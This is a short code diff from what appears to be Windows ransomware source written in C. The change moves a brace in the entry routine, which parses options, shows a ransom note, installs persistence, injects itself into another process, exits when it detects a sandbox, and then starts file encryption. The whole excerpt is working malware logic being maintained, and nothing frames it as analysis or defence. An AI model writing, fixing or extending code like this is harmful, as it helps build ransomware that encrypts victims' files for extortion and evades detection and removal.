@@ -838,8 +838,9 @@ int _is_forced(void);
 void _kill_recovery(void);
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
-      if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); } }
+      if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); }
+    }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && _sandbox()) ExitProcess(0);
     ECRYPT_init();
